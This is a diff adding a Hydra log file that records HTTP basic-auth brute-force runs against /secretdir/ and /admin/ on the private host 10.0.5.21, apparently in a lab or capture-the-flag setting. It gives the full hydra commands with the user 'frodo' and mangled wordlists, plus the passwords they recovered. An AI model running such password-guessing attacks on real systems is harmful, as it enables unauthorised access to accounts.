@@ -1,0 +1,5 @@
+# Hydra v9.5 run at 2026-02-16 10:41:45 on 10.0.5.21 http-get (hydra -l frodo -P frodo.mangled.txt -f -o frodo_results.txt 10.0.5.21 http-get /secretdir/)
+[80][http-get] host: 10.0.5.21   login: frodo   password: F
+# Hydra v9.5 run at 2026-02-16 10:45:13 on 10.0.5.21 http-get (hydra -l frodo -P frodo.mangled.txt -f -o frodo_results.txt 10.0.5.21 http-get /admin/)
+# Hydra v9.5 run at 2026-02-16 12:00:05 on 10.0.5.21 http-get (hydra -l frodo -P frodo.mangled2.txt -f -o frodo_results.txt 10.0.5.21 http-get /admin/)
+[80][http-get] host: 10.0.5.21   login: frodo   password: 1Brandywine
